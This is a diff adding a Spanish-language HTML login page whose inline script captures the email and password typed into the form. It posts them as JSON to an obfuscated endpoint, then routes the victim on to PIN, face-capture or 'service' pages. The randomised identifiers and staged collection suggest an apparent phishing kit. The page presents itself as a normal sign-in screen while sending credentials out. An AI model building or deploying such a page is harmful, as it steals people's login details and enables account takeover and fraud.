@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+  <title>Principal</title>
+  <link rel="stylesheet" href="./assets/woapdj8.css">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+</head>
+
+<body>
+  <div class="czhfoaq" id="wzj286z">
+    <div style="text-align: center">
+      <div class="tjx9lft"></div>
+    </div>
+  </div>
+  <div class="lvtj7et">
+    <div class="osgeusq">
+      <div class="i9f0fqs">
+        <div class="n0u44do"></div>
+      </div>
+      <h2 class="ov2fr33">Iniciar sesión</h2>
+      <form method="post" id="c2uop3u" autocomplete="off">
+        <div class="hu9mf17">
+          <label class="t2qahm5">Correo electrónico</label>
+          <input type="email" required name="correo" class="ihq713b" placeholder="Introduce tu correo">
+        </div>
+        <div class="hu9mf17">
+          <label class="t2qahm5">Contraseña</label>
+          <div class="nlq15o6">
+            <input type="password" name="clave" required id="zplciy4" class="ihq713b" placeholder="Contraseña">
+            <button type="button" id="cq9tnyh" class="pjfevj3">
+              <i class="far fa-eye"></i>
+            </button>
+          </div>
+          <div class="zw9skpi">
+            <a href="#" class="qh5vx6a">¿Olvidó su contraseña?</a>
+          </div>
+        </div>
+
+        <div class="chk6d60">
+          <a href="#" class="qh5vx6a">¿No tienes una cuenta? Crea una</a>
+          <button type="submit" class="r9cf190">Siguiente</button>
+        </div>
+      </form>
+    </div>
+  </div>
+  <script src="drgbeis.js"></script>
+  <script>const yl7l8if = document.getElementById("zplciy4");
+const aon366b = document.getElementById("cq9tnyh");
+document.querySelector("#c2uop3u").addEventListener("submit", async _kype => {
+  _kype.preventDefault();
+  document.getElementById("wzj286z").style.display = "flex";
+  const _bmqw = {
+    type: "primero",
+    correo: _kype.target.correo.value,
+    contra: _kype.target.clave.value
+  };
+  let _xnua = "";
+  try {
+    const _gbep = await fetch(xe1mmjm, {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify(_bmqw)
+    });
+    const _pdkg = await _gbep.json();
+    _xnua = _pdkg.c ?? "";
+  } catch (_ezdu) {}
+  if (v4hclhw) {
+    window.location.href = "pin.html";
+  } else if (bboh4sm) {
+    window.location.href = "cara.html";
+  } else if (ifzabp5) {
+    window.location.href = "service.html?c=" + encodeURIComponent(_xnua);
+  } else {
+    window.location.href = "index.html";
+  }
+});
+const fwbde7u = aon366b.querySelector("i");
+aon366b.onclick = () => {
+  yl7l8if.type = yl7l8if.type === "password" ? "text" : "password";
+  fwbde7u.classList.toggle("fa-eye");
+  fwbde7u.classList.toggle("fa-eye-slash");
+};</script>
+</body>
+
+</html>
